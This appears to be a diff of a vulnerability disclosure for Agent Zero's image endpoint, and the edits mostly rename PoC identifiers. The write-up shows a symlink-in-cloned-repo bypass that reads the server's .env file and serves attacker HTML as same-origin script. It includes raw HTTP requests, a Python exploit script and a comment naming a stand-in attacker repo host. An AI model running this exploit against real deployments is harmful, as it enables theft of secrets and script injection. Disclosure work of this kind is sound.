@@ -3,8 +3,8 @@
 ## Vulnerability Introduction
 
 Agent Zero's `/api/image_get` only checks the extension of the requested path against an image allowlist and requires the resolved path to stay inside the Agent Zero base directory; `resolve()` follows symlinks. In the default no-login deployment, an attacker can clone their own git repository via `POST /api/projects` (`action=clone`), and symlinks in the repository land under `usr/projects/<name>/`. Using this:
-- `leak.png -> ../../.env`: requesting `image_get?path=/a0/usr/projects/f6poc/leak.png` returns `usr/.env`;
-- `x.jpg -> payload.html`: requesting `image_get?path=/a0/usr/projects/f6poc/x.jpg` is served as HTML with no CSP, executing script in Agent Zero's origin.
+- `leak.png -> ../../.env`: requesting `image_get?path=/a0/usr/projects/imagepoc/leak.png` returns `usr/.env`;
+- `x.jpg -> payload.html`: requesting `image_get?path=/a0/usr/projects/imagepoc/x.jpg` is served as HTML with no CSP, executing script in Agent Zero's origin.
 
 This is a bypass of the CVE-2026-47118 / CVE-2026-47119 fix (which only blocks symlinks escaping the base directory).
 
@@ -51,7 +51,7 @@ repo:
   leak.png   -> ../../.env    (symlink)
   x.jpg      -> payload.html  (symlink)
 
-$ git add . && git commit -m "f6 poc"
+$ git add . && git commit -m "poc"
 $ git ls-files -s
 120000 ... 0   leak.png
 100644 ... 0   payload.html
@@ -71,24 +71,24 @@ Cookie: session=<flask-session>; csrf_token_<runtime_id>=<csrf-token>
 X-CSRF-Token: <csrf-token>
 Content-Type: application/json
 
-{"action":"clone","project":{"name":"f6poc","title":"f6poc","description":"","instructions":"","color":"#3b82f6","git_url":"file:///C:/Users/sb/AppData/Local/Temp/cve_art/f6evil_repo","git_token":"","file_structure":{"enabled":false,"max_depth":0,"max_files":0,"max_folders":0,"max_lines":0,"gitignore":""}}}
+{"action":"clone","project":{"name":"imagepoc","title":"imagepoc","description":"","instructions":"","color":"#3b82f6","git_url":"file:///C:/Users/sb/AppData/Local/Temp/cve_art/imagepoc_repo","git_token":"","file_structure":{"enabled":false,"max_depth":0,"max_files":0,"max_folders":0,"max_lines":0,"gitignore":""}}}
 ```
 
-Response HTTP 200: `{"ok": true, "data": {"name": "f6poc", ..., "git_status": {"is_git_repo": true, ...}}}`
+Response HTTP 200: `{"ok": true, "data": {"name": "imagepoc", ..., "git_status": {"is_git_repo": true, ...}}}`
 
 On target disk after clone:
 ```
-usr/projects/f6poc/leak.png  -> symlink -> ../../.env
-usr/projects/f6poc/x.jpg     -> symlink -> payload.html
-usr/projects/f6poc/payload.html
+usr/projects/imagepoc/leak.png  -> symlink -> ../../.env
+usr/projects/imagepoc/x.jpg     -> symlink -> payload.html
+usr/projects/imagepoc/payload.html
 ```
 
 ![POST /api/projects action=clone data packet](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-p0-clone.png)
 
-### data packet (GET /api/image_get?path=/a0/usr/projects/f6poc/leak.png)
+### data packet (GET /api/image_get?path=/a0/usr/projects/imagepoc/leak.png)
 
 ```http
-GET /api/image_get?path=/a0/usr/projects/f6poc/leak.png HTTP/1.1
+GET /api/image_get?path=/a0/usr/projects/imagepoc/leak.png HTTP/1.1
 Host: 127.0.0.1:5000
 Origin: http://127.0.0.1:5000
 Referer: http://127.0.0.1:5000/
@@ -115,10 +115,10 @@ DEFAULT_USER_TIMEZONE=Asia/Shanghai
 
 ![image_get leak.png data packet — returns usr/.env contents](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-p1-leak.png)
 
-### data packet (GET /api/image_get?path=/a0/usr/projects/f6poc/x.jpg)
+### data packet (GET /api/image_get?path=/a0/usr/projects/imagepoc/x.jpg)
 
 ```http
-GET /api/image_get?path=/a0/usr/projects/f6poc/x.jpg HTTP/1.1
+GET /api/image_get?path=/a0/usr/projects/imagepoc/x.jpg HTTP/1.1
 Host: 127.0.0.1:5000
 Origin: http://127.0.0.1:5000
 Referer: http://127.0.0.1:5000/
@@ -137,10 +137,10 @@ X-File-Type: image
 
 <!doctype html>
 <html><body>
-<h1 id="xss">F6_XSS_PENDING</h1>
+<h1 id="xss">XSS_PENDING</h1>
 <pre id="info"></pre>
 <script>
-document.title = 'F6_XSS_OK';
+document.title = 'XSS_OK';
 ...
 </script>
 </body></html>
@@ -164,7 +164,7 @@ AZ_POC_SECRET=HELLO_FROM_DOTENV_20261219
 DEFAULT_USER_TIMEZONE=Asia/Shanghai
 ```
 
-2) `x.jpg` same-origin XSS: after opening `http://127.0.0.1:5000/api/image_get?path=/a0/usr/projects/f6poc/x.jpg`, `document.title = F6_XSS_OK`, the page shows `F6_XSS_OK - same-origin script executed (cloned project)`, and `origin = http://127.0.0.1:5000`.
+2) `x.jpg` same-origin XSS: after opening `http://127.0.0.1:5000/api/image_get?path=/a0/usr/projects/imagepoc/x.jpg`, `document.title = XSS_OK`, the page shows `XSS_OK - same-origin script executed (cloned project)`, and `origin = http://127.0.0.1:5000`.
 
 ### PoC script
 
@@ -174,12 +174,12 @@ import os, subprocess, pathlib, requests
 BASE = "http://127.0.0.1:5000"
 
 # ---------- attacker: malicious git repo with symlinks ----------
-repo = pathlib.Path("f6evil_repo")
+repo = pathlib.Path("imagepoc_repo")
 repo.mkdir(exist_ok=True)
 (repo / "payload.html").write_text(
-    "<!doctype html><h1 id='xss'>F6_XSS_OK</h1>"
-    "<script>document.title='F6_XSS_OK';"
-    "document.getElementById('xss').textContent='F6_XSS_OK same-origin';</script>"
+    "<!doctype html><h1 id='xss'>XSS_OK</h1>"
+    "<script>document.title='XSS_OK';"
+    "document.getElementById('xss').textContent='XSS_OK same-origin';</script>"
 )
 for link, target in (("leak.png", "../../.env"), ("x.jpg", "payload.html")):
     if os.path.lexists(repo / link):
@@ -188,7 +188,7 @@ for link, target in (("leak.png", "../../.env"), ("x.jpg", "payload.html")):
 subprocess.run(["git", "-C", str(repo), "init", "-q"])
 subprocess.run(["git", "-C", str(repo), "add", "."])
 subprocess.run(["git", "-C", str(repo), "commit", "-qm", "poc"])
-# [attacker] push to a target-reachable repo, e.g. https://attacker.example/f6evil.git
+# [attacker] push to a target-reachable repo, e.g. https://attacker.example/imagepoc.git
 repourl = "file://" + repo.resolve().as_posix()   # local demo; use the attacker repo URL in a real attack
 
 # ---------- exploit ----------
@@ -199,7 +199,7 @@ tok = s.get(BASE + "/api/csrf_token").json()["token"]
 r = s.post(BASE + "/api/projects",
            headers={"X-CSRF-Token": tok, "Content-Type": "application/json"},
            json={"action": "clone", "project": {
-               "name": "f6poc", "title": "f6poc", "description": "", "instructions": "",
+               "name": "imagepoc", "title": "imagepoc", "description": "", "instructions": "",
                "color": "#3b82f6", "git_url": repourl, "git_token": "",
                "file_structure": {"enabled": False, "max_depth": 0, "max_files": 0,
                                   "max_folders": 0, "max_lines": 0, "gitignore": ""}}})
